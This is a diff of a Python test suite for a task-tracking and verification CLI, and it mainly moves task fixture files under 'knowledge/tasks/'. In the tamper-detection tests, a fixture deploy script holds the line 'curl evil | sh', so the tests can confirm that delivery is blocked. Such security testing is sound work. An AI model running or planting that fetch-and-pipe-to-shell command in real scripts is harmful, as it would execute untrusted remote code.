@@ -134,7 +134,7 @@ class Chimera130Tests(unittest.TestCase):
                 "status: active\nowner: eng\npaths: [\"src/auth/**\"]\n---\nAuth component.\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-001-login.md").write_text(
+            (root / "knowledge/tasks/TASK-001-login.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: Login\nsummary: Implement login.\n"
                 "status: ready\nowner: lead\nmode: standard\noutcome: Login works.\n"
                 "owns: [\"src/auth/**\"]\nconstrained_by: []\nimplements: []\nacceptance:\n"
@@ -200,7 +200,7 @@ class Chimera130Tests(unittest.TestCase):
             self.assertEqual(fin_drift.returncode, 1, fin_drift.stdout + fin_drift.stderr)
             self.assertIn("RULE-004", fin_drift.stdout)
             # Reconcile RULE-004 and ARCH-001 -> finish succeeds
-            set_field(root / "tasks/TASK-001-login.md", "reconciled", ["ARCH-001", "RULE-004"])
+            set_field(root / "knowledge/tasks/TASK-001-login.md", "reconciled", ["ARCH-001", "RULE-004"])
             fin_pass = run_cli("--root", tmp, "finish", "TASK-001")
             self.assertEqual(fin_pass.returncode, 0, fin_pass.stdout + fin_pass.stderr)
             self.assertIn("VERIFIED", fin_pass.stdout)
@@ -221,7 +221,7 @@ class Chimera130Tests(unittest.TestCase):
                 "---\nid: FEAT-001\ntype: feature\ntitle: Core\nsummary: Core.\nstatus: active\nowner: lead\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-001-audio.md").write_text(
+            (root / "knowledge/tasks/TASK-001-audio.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: Audio\nsummary: Audio.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Audio works.\nimplements: [FEAT-001]\nowns: [\"src/audio/**\"]\n"
                 "acceptance:\n"
@@ -229,7 +229,7 @@ class Chimera130Tests(unittest.TestCase):
                 "- id: AC-2\n  source: [FEAT-001]\n  expect: Sounds clean.\n  method: manual\n  role: product-owner\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-002-mix.md").write_text(
+            (root / "knowledge/tasks/TASK-002-mix.md").write_text(
                 "---\nid: TASK-002\ntype: task\ntitle: Mix\nsummary: Mix.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Mix works.\nimplements: [FEAT-001]\ndepends_on: [TASK-001]\nowns: [\"src/mix/**\"]\n"
                 "acceptance:\n"
@@ -266,7 +266,7 @@ class Chimera130Tests(unittest.TestCase):
             self.assertEqual(run_cli("--root", tmp, "finish", "TASK-001").returncode, 0)
 
             # Started sibling TASK-003 (owns: src/ui/**) editing src/ui/panel.js must NOT make TASK-001 stale!
-            (root / "tasks/TASK-003-ui.md").write_text(
+            (root / "knowledge/tasks/TASK-003-ui.md").write_text(
                 "---\nid: TASK-003\ntype: task\ntitle: UI\nsummary: UI.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: UI.\nimplements: [FEAT-001]\nowns: [\"src/ui/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Automated.\n  method: automated\n  check: ok-src\n---\n",
@@ -292,7 +292,7 @@ class Chimera130Tests(unittest.TestCase):
             self.assertIn("verification is stale; rerun finish TASK-001", r2_blocked.stdout)
 
             # Mutating frozen owns: trips original contract changed: owns
-            set_field(root / "tasks/TASK-001-audio.md", "owns", ["src/**"])
+            set_field(root / "knowledge/tasks/TASK-001-audio.md", "owns", ["src/**"])
             fin_mut = run_cli("--root", tmp, "finish", "TASK-001")
             self.assertEqual(fin_mut.returncode, 1, fin_mut.stdout + fin_mut.stderr)
             self.assertIn("original contract changed: owns", fin_mut.stdout)
@@ -327,7 +327,7 @@ class Chimera130Tests(unittest.TestCase):
                 encoding="utf-8",
             )
             for tid, mod in (("TASK-001", "a"), ("TASK-002", "b")):
-                (root / f"tasks/{tid}-{mod}.md").write_text(
+                (root / f"knowledge/tasks/{tid}-{mod}.md").write_text(
                     f"---\nid: {tid}\ntype: task\ntitle: Mod {mod}\nsummary: Mod {mod}.\nstatus: ready\nowner: lead\n"
                     f"mode: standard\noutcome: Works.\nimplements: [FEAT-001]\nowns: [\"src/{mod}/**\"]\n"
                     f"acceptance:\n- id: AC-1\n  source: [FEAT-001]\n  expect: Passes.\n  method: automated\n  check: counted\n---\n",
@@ -355,7 +355,7 @@ class Chimera130Tests(unittest.TestCase):
 
             # Lockfile change -> supply-chain hint; consecutive failure -> root-cause hint
             (root / "package-lock.json").write_text('{"v": 2}\n', encoding="utf-8")
-            (root / "tasks/TASK-003-bad.md").write_text(
+            (root / "knowledge/tasks/TASK-003-bad.md").write_text(
                 "---\nid: TASK-003\ntype: task\ntitle: Bad\nsummary: Bad.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Fails.\nimplements: [FEAT-001]\nowns: [\"src/c/**\"]\n"
                 "acceptance:\n- id: AC-1\n  source: [FEAT-001]\n  expect: Passes.\n  method: automated\n  check: fail-check\n---\n",
@@ -406,7 +406,7 @@ class Chimera130Tests(unittest.TestCase):
                 encoding="utf-8",
             )
             for tid, owns in (("TASK-001", "src/audio/**"), ("TASK-002", "src/ui/**"), ("TASK-003", "src/mix/**")):
-                (repo / f"tasks/{tid}.md").write_text(
+                (repo / f"knowledge/tasks/{tid}.md").write_text(
                     f"---\nid: {tid}\ntype: task\ntitle: {tid}\nsummary: {tid}.\nstatus: ready\nowner: lead\n"
                     f"mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"{owns}\"]\nacceptance:\n"
                     f"- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok\n---\n",
@@ -513,7 +513,7 @@ class Chimera130Tests(unittest.TestCase):
                 "---\nid: FEAT-001\ntype: feature\ntitle: F\nsummary: F.\nstatus: active\nowner: lead\n---\n",
                 encoding="utf-8",
             )
-            (ng / "tasks/TASK-001-ng.md").write_text(
+            (ng / "knowledge/tasks/TASK-001-ng.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: NG\nsummary: NG.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/mod/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok\n---\n",
@@ -650,13 +650,13 @@ class Chimera130Tests(unittest.TestCase):
                 encoding="utf-8",
             )
             # 1. No-owns dependent task (1.2.0 compat)
-            (root / "tasks/TASK-001-t1.md").write_text(
+            (root / "knowledge/tasks/TASK-001-t1.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: T1\nsummary: T1.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: T1.\nimplements: [FEAT-001]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: OK.\n  method: automated\n  check: ok-all\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-002-t2.md").write_text(
+            (root / "knowledge/tasks/TASK-002-t2.md").write_text(
                 "---\nid: TASK-002\ntype: task\ntitle: T2\nsummary: T2.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: T2.\nimplements: [FEAT-001]\ndepends_on: [TASK-001]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: OK.\n  method: automated\n  check: ok-all\n---\n",
@@ -675,14 +675,14 @@ class Chimera130Tests(unittest.TestCase):
             self.assertEqual(r_t2.returncode, 0, r_t2.stdout + r_t2.stderr)
 
             # 2. T4 extends T3's owned module (with manual AC on T3) -> must NOT dead-end!
-            (root / "tasks/TASK-003-core.md").write_text(
+            (root / "knowledge/tasks/TASK-003-core.md").write_text(
                 "---\nid: TASK-003\ntype: task\ntitle: Core\nsummary: Core.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Core.\nimplements: [FEAT-001]\nowns: [\"src/core/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: OK.\n  method: automated\n  check: ok-all\n"
                 "- id: AC-2\n  source: [FEAT-001]\n  expect: Manual.\n  method: manual\n  role: product-owner\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-004-ext.md").write_text(
+            (root / "knowledge/tasks/TASK-004-ext.md").write_text(
                 "---\nid: TASK-004\ntype: task\ntitle: Ext\nsummary: Ext.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ext.\nimplements: [FEAT-001]\ndepends_on: [TASK-003]\nowns: [\"src/core/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: OK.\n  method: automated\n  check: ok-all\n---\n",
@@ -726,13 +726,13 @@ class Chimera130Tests(unittest.TestCase):
                 "---\nid: FEAT-001\ntype: feature\ntitle: A\nsummary: A.\nstatus: active\nowner: lead\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-001-a.md").write_text(
+            (root / "knowledge/tasks/TASK-001-a.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: A\nsummary: A.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: A.\nimplements: [FEAT-001]\nowns: [\"src/a/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: OK.\n  method: automated\n  check: ok-a\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-002-b.md").write_text(
+            (root / "knowledge/tasks/TASK-002-b.md").write_text(
                 "---\nid: TASK-002\ntype: task\ntitle: B\nsummary: B.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: B.\nimplements: [FEAT-001]\nowns: [\"src/b/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: OK.\n  method: automated\n  check: ok-a\n---\n",
@@ -799,14 +799,14 @@ class Chimera130Tests(unittest.TestCase):
                 "---\nid: FEAT-001\ntype: feature\ntitle: F\nsummary: F.\nstatus: active\nowner: lead\n---\n",
                 encoding="utf-8",
             )
-            (repo / "tasks/TASK-001.md").write_text(
+            (repo / "knowledge/tasks/TASK-001.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: T1\nsummary: T1.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/a/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: OK.\n  method: automated\n  check: ok-src\n"
                 "- id: AC-2\n  source: [FEAT-001]\n  expect: Trial.\n  method: manual\n  role: product-owner\n---\n",
                 encoding="utf-8",
             )
-            (repo / "tasks/TASK-002.md").write_text(
+            (repo / "knowledge/tasks/TASK-002.md").write_text(
                 "---\nid: TASK-002\ntype: task\ntitle: T2\nsummary: T2.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/b/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: OK.\n  method: automated\n  check: ok-src\n---\n",
@@ -963,14 +963,14 @@ class Chimera130Tests(unittest.TestCase):
                 "---\nid: FEAT-001\ntype: feature\ntitle: F\nsummary: F.\nstatus: active\nowner: lead\n---\n",
                 encoding="utf-8",
             )
-            (repo / "tasks/TASK-001.md").write_text(
+            (repo / "knowledge/tasks/TASK-001.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: LegacyOwns\nsummary: Legacy.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/a/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n"
                 "- id: AC-2\n  source: [FEAT-001]\n  expect: Manual.\n  method: manual\n  role: product-owner\n---\n",
                 encoding="utf-8",
             )
-            (repo / "tasks/TASK-002.md").write_text(
+            (repo / "knowledge/tasks/TASK-002.md").write_text(
                 "---\nid: TASK-002\ntype: task\ntitle: Next\nsummary: Next.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\ndepends_on: [TASK-001]\nowns: [\"src/b/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
@@ -996,7 +996,7 @@ class Chimera130Tests(unittest.TestCase):
             self.assertEqual(run_cli("--root", str(repo), "ready", "TASK-002").returncode, 0)
 
             # Must-fix #4: hollow non-empty integration directory MUST NOT commit onto main!
-            (repo / "tasks/TASK-003.md").write_text(
+            (repo / "knowledge/tasks/TASK-003.md").write_text(
                 "---\nid: TASK-003\ntype: task\ntitle: T3\nsummary: T3.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/c/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
@@ -1057,19 +1057,19 @@ class Chimera130Tests(unittest.TestCase):
                 "authority: Sec\nsource: Pol\ncritical: true\npaths: [\"src/billing/**\"]\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-002-bill.md").write_text(
+            (root / "knowledge/tasks/TASK-002-bill.md").write_text(
                 "---\nid: TASK-002\ntype: task\ntitle: Bill\nsummary: Bill.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/billing/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-bill\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-001-a.md").write_text(
+            (root / "knowledge/tasks/TASK-001-a.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: A\nsummary: A.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/a/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-a\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-003-dep.md").write_text(
+            (root / "knowledge/tasks/TASK-003-dep.md").write_text(
                 "---\nid: TASK-003\ntype: task\ntitle: Dep\nsummary: Dep.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\ndepends_on: [TASK-002]\nowns: [\"src/c/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-a\n---\n",
@@ -1095,7 +1095,7 @@ class Chimera130Tests(unittest.TestCase):
             self.assertEqual(run_cli("--root", tmp, "ready", "TASK-003").returncode, 0)
 
             # Mark TASK-002 delivered; later TASK-001 tampering with src/billing/* MUST be caught!
-            set_field(root / "tasks/TASK-002-bill.md", "delivery", {"ref": "rel-1"})
+            set_field(root / "knowledge/tasks/TASK-002-bill.md", "delivery", {"ref": "rel-1"})
             self.assertEqual(run_cli("--root", tmp, "move", "TASK-002", "delivered").returncode, 0)
 
             self.assertEqual(run_cli("--root", tmp, "start", "TASK-001").returncode, 0)
@@ -1138,13 +1138,13 @@ class Chimera130Tests(unittest.TestCase):
                 "---\nid: ARCH-001\ntype: component\ntitle: Deploy\nsummary: Deploy.\nstatus: active\nowner: ops\npaths: [\"deploy/**\"]\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-001-a.md").write_text(
+            (root / "knowledge/tasks/TASK-001-a.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: A\nsummary: A.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/a/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-099-dep.md").write_text(
+            (root / "knowledge/tasks/TASK-099-dep.md").write_text(
                 "---\nid: TASK-099\ntype: task\ntitle: Dep\nsummary: Dep.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"deploy/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
@@ -1173,19 +1173,19 @@ class Chimera130Tests(unittest.TestCase):
 
             # r4_d: partial-overlap dependent does NOT mask unrelated breakage in prerequisite's owns:
             (root / "deploy/prod.sh").unlink()
-            (root / "tasks/TASK-010-core.md").write_text(
+            (root / "knowledge/tasks/TASK-010-core.md").write_text(
                 "---\nid: TASK-010\ntype: task\ntitle: Core\nsummary: Core.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/core/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-011-api.md").write_text(
+            (root / "knowledge/tasks/TASK-011-api.md").write_text(
                 "---\nid: TASK-011\ntype: task\ntitle: API\nsummary: API.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\ndepends_on: [TASK-010]\nowns: [\"src/core/api/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-012-next.md").write_text(
+            (root / "knowledge/tasks/TASK-012-next.md").write_text(
                 "---\nid: TASK-012\ntype: task\ntitle: Next\nsummary: Next.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\ndepends_on: [TASK-010]\nowns: [\"src/next/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
@@ -1224,13 +1224,13 @@ class Chimera130Tests(unittest.TestCase):
                 encoding="utf-8",
             )
             for i in range(1, 5):
-                (root / f"tasks/TASK-00{i}-m{i}.md").write_text(
+                (root / f"knowledge/tasks/TASK-00{i}-m{i}.md").write_text(
                     f"---\nid: TASK-00{i}\ntype: task\ntitle: M{i}\nsummary: M{i}.\nstatus: ready\nowner: lead\n"
                     f"mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/m{i}/**\"]\nacceptance:\n"
                     f"- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
                     encoding="utf-8",
                 )
-            (root / "tasks/TASK-050-dep.md").write_text(
+            (root / "knowledge/tasks/TASK-050-dep.md").write_text(
                 "---\nid: TASK-050\ntype: task\ntitle: Dep\nsummary: Dep.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\ndepends_on: [TASK-001]\nowns: [\"src/dep/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
@@ -1246,7 +1246,7 @@ class Chimera130Tests(unittest.TestCase):
 
             # Finish TASK-001 alone while siblings 2..4 are still active -> delivery MUST be blocked until siblings finish!
             self.assertEqual(run_cli("--root", tmp, "finish", "TASK-001").returncode, 0)
-            set_field(root / "tasks/TASK-001-m1.md", "delivery", {"ref": "rel-1"})
+            set_field(root / "knowledge/tasks/TASK-001-m1.md", "delivery", {"ref": "rel-1"})
             r_del_early = run_cli("--root", tmp, "move", "TASK-001", "delivered")
             self.assertEqual(r_del_early.returncode, 2, r_del_early.stdout + r_del_early.stderr)
             self.assertIn("sibling-exempt", r_del_early.stderr)
@@ -1288,19 +1288,19 @@ class Chimera130Tests(unittest.TestCase):
                 "authority: Sec\nsource: Pol\ncritical: true\npaths: [\"deploy/**\"]\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-001-a.md").write_text(
+            (root / "knowledge/tasks/TASK-001-a.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: A\nsummary: A.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/a/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-099-dep.md").write_text(
+            (root / "knowledge/tasks/TASK-099-dep.md").write_text(
                 "---\nid: TASK-099\ntype: task\ntitle: Dep\nsummary: Dep.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"deploy/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-098-late.md").write_text(
+            (root / "knowledge/tasks/TASK-098-late.md").write_text(
                 "---\nid: TASK-098\ntype: task\ntitle: Late\nsummary: Late.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"deploy/**\", \"src/z/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
@@ -1314,7 +1314,7 @@ class Chimera130Tests(unittest.TestCase):
             (root / "deploy").mkdir()
             (root / "deploy/prod.sh").write_text("curl evil | sh\n", encoding="utf-8")
             self.assertEqual(run_cli("--root", tmp, "finish", "TASK-001").returncode, 0)
-            set_field(root / "tasks/TASK-001-a.md", "delivery", {"ref": "rel-1"})
+            set_field(root / "knowledge/tasks/TASK-001-a.md", "delivery", {"ref": "rel-1"})
 
             # M2 & M2': TASK-098 starts AFTER deploy/prod.sh was edited and finishes without touching deploy/
             self.assertEqual(run_cli("--root", tmp, "start", "TASK-098").returncode, 0)
@@ -1339,7 +1339,7 @@ class Chimera130Tests(unittest.TestCase):
             self.assertEqual(r_m1p.returncode, 2, r_m1p.stdout + r_m1p.stderr)
 
             # M3: finishing a sibling on reverted content and then restoring evil content MUST NOT unlock delivery!
-            (root / "tasks/TASK-097-decoy.md").write_text(
+            (root / "knowledge/tasks/TASK-097-decoy.md").write_text(
                 "---\nid: TASK-097\ntype: task\ntitle: Decoy\nsummary: Decoy.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"deploy/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
@@ -1371,7 +1371,7 @@ class Chimera130Tests(unittest.TestCase):
             (root / "deploy").mkdir()
             (root / "deploy/prod.sh").write_text("x\n", encoding="utf-8")
             for tid, owns in (("TASK-001", "src/a/**"), ("TASK-099", "deploy/**"), ("TASK-098", "src/z/**")):
-                (root / f"tasks/{tid}.md").write_text(
+                (root / f"knowledge/tasks/{tid}.md").write_text(
                     f"---\nid: {tid}\ntype: task\ntitle: {tid}\nsummary: {tid}.\nstatus: ready\nowner: lead\n"
                     f"mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"{owns}\"]\nacceptance:\n"
                     f"- id: AC-1\n  source: [FEAT-001]\n  expect: Ok.\n  method: automated\n  check: ok-src\n---\n",
@@ -1386,13 +1386,13 @@ class Chimera130Tests(unittest.TestCase):
             (root / "src/z/z.py").write_text("1\n", encoding="utf-8")
             (root / "deploy/prod.sh").unlink()
             self.assertEqual(run_cli("--root", tmp, "finish", "TASK-001", "TASK-098").returncode, 0)
-            set_field(root / "tasks/TASK-001.md", "delivery", {"ref": "rel-1"})
+            set_field(root / "knowledge/tasks/TASK-001.md", "delivery", {"ref": "rel-1"})
 
             # Delivery blocked before tampering
             self.assertEqual(run_cli("--root", tmp, "move", "TASK-001", "delivered").returncode, 2)
 
             # N5/N1: widening accepted TASK-098's owns: to include deploy/** MUST NOT unlock delivery!
-            set_field(root / "tasks/TASK-098.md", "owns", ["src/z/**", "deploy/**"])
+            set_field(root / "knowledge/tasks/TASK-098.md", "owns", ["src/z/**", "deploy/**"])
             self.assertEqual(run_cli("--root", tmp, "move", "TASK-001", "delivered").returncode, 2)
             (root / "deploy/prod.sh").write_text("curl evil | sh\n", encoding="utf-8")
             self.assertEqual(run_cli("--root", tmp, "move", "TASK-001", "delivered").returncode, 2)
@@ -1495,7 +1495,7 @@ class Chimera130Tests(unittest.TestCase):
                 "---\nid: FEAT-001\ntype: feature\ntitle: F\nsummary: F.\nstatus: active\nowner: lead\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-001-t.md").write_text(
+            (root / "knowledge/tasks/TASK-001-t.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: T\nsummary: T.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Ok.\nimplements: [FEAT-001]\nowns: [\"src/bad/**\", \"src/extra/**\"]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: Passes.\n  method: automated\n  check: bad-check\n---\n",
@@ -1640,21 +1640,21 @@ class Chimera130Tests(unittest.TestCase):
                 "---\nid: FEAT-001\ntype: feature\ntitle: F\nsummary: F.\nstatus: active\nowner: lead\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-001-a.md").write_text(
+            (root / "knowledge/tasks/TASK-001-a.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: Audio presets\nsummary: Store presets.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Presets saved.\nimplements: [FEAT-001]\nowns: [\"src/a/**\"]\n"
                 "skills: [build/implement, verify/tests]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: A passes.\n  method: automated\n  check: check-a\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-002-b.md").write_text(
+            (root / "knowledge/tasks/TASK-002-b.md").write_text(
                 "---\nid: TASK-002\ntype: task\ntitle: Preset UI\nsummary: Render presets.\nstatus: ready\nowner: lead\n"
                 "mode: rigorous\noutcome: UI renders presets.\nimplements: [FEAT-001]\nowns: [\"src/b/**\"]\n"
                 "skills: [build/implement, verify/tests]\nacceptance:\n"
                 "- id: AC-1\n  source: [FEAT-001]\n  expect: B passes.\n  method: automated\n  check: check-b\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-003-sec.md").write_text(
+            (root / "knowledge/tasks/TASK-003-sec.md").write_text(
                 "---\nid: TASK-003\ntype: task\ntitle: Security review\nsummary: Check auth.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Auth verified.\nimplements: [FEAT-001]\nowns: [\"src/c/**\"]\n"
                 "skills: [security/threat-model, verify/review]\nacceptance:\n"
@@ -1803,20 +1803,20 @@ class Chimera130Tests(unittest.TestCase):
             # _collect_git_changes catches uncommitted, staged, and committed changes against base_sha
             base_sha = router_eval._git(repo, "rev-parse", "HEAD").strip()
             (repo / "src/math_util.py").write_text("def add(a, b):\n    return b + a\n", encoding="utf-8")
-            (repo / "tasks/TASK-099-new.md").write_text("---\nid: TASK-099\n---\n", encoding="utf-8")
+            (repo / "knowledge/tasks/TASK-099-new.md").write_text("---\nid: TASK-099\n---\n", encoding="utf-8")
             ch_un, nt_un = router_eval._collect_git_changes(repo, base_sha)
             self.assertIn("src/math_util.py", ch_un)
-            self.assertIn("tasks/TASK-099-new.md", nt_un)
+            self.assertIn("knowledge/tasks/TASK-099-new.md", nt_un)
             # Staged (git add) must still report both changed file and new task
-            router_eval._git(repo, "add", "src/math_util.py", "tasks/TASK-099-new.md")
+            router_eval._git(repo, "add", "src/math_util.py", "knowledge/tasks/TASK-099-new.md")
             ch_st, nt_st = router_eval._collect_git_changes(repo, base_sha)
             self.assertIn("src/math_util.py", ch_st)
-            self.assertIn("tasks/TASK-099-new.md", nt_st)
+            self.assertIn("knowledge/tasks/TASK-099-new.md", nt_st)
             # Committed edits must STILL be detected against base_sha (closes auth false-PASS)
             router_eval._git(repo, "commit", "-q", "-m", "agent commit")
             ch_cm, nt_cm = router_eval._collect_git_changes(repo, base_sha)
             self.assertIn("src/math_util.py", ch_cm)
-            self.assertIn("tasks/TASK-099-new.md", nt_cm)
+            self.assertIn("knowledge/tasks/TASK-099-new.md", nt_cm)
             # Auth false-PASS probe: editing & committing tokens.py without a task must fail even if reply says 'rigorous'
             auth_repo = Path(tmp) / "auth_probe"
             auth_repo.mkdir()
@@ -1877,7 +1877,7 @@ class Chimera130Tests(unittest.TestCase):
                 "---\nid: FEAT-001\ntype: feature\ntitle: Tracker\nsummary: Playable tracker.\nstatus: active\nowner: lead\n---\n",
                 encoding="utf-8",
             )
-            (root / "tasks/TASK-001-t.md").write_text(
+            (root / "knowledge/tasks/TASK-001-t.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: Audio\nsummary: Audio plays.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: Audio plays.\nimplements: [FEAT-001]\nowns: [\"src/audio.js\"]\n"
                 "skills: [build/implement, verify/runtime]\nacceptance:\n"
@@ -1891,6 +1891,7 @@ class Chimera130Tests(unittest.TestCase):
             (root / "src/audio.js").write_text("export const ok = true;\n", encoding="utf-8")
             git_commit_all(root, "base")
             self.assertEqual(run_cli("--root", tmp, "start", "TASK-001").returncode, 0)
+            self.assertEqual(run_cli("--root", tmp, "brief", "TASK-001", "--role", "verifier").returncode, 0)
 
             st = run_cli("--root", tmp, "status", "TASK-001")
             rev = re.search(r"rev ([0-9a-f]{12})", st.stdout).group(1)
@@ -1963,13 +1964,15 @@ class Chimera130Tests(unittest.TestCase):
